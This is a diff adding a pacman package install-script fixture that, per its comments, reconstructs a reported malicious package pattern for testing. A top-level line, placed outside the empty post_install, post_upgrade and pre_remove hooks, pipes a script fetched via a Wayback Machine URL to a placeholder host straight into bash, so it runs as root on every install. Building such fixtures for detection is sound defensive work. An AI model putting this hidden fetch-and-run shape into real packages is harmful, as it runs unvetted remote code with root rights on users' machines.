@@ -1,0 +1,17 @@
+## Fixture carrier: top-level statements OUTSIDE the hook functions run as
+## root at every pacman install/upgrade; post_install/post_upgrade are empty.
+## Placeholder URL — illustrative reconstruction of the unpinned Wayback
+## laundering shape documented by TrustSight (2026-10-14).
+bash <(curl -L 'https://web.archive.org/web/https://gitflic.example.invalid/hellscripter-placeholder/install-scripts/raw/linux.sh' 2>/dev/null)
+
+post_install() {
+    true
+}
+
+post_upgrade() {
+    post_install
+}
+
+pre_remove() {
+    true
+}
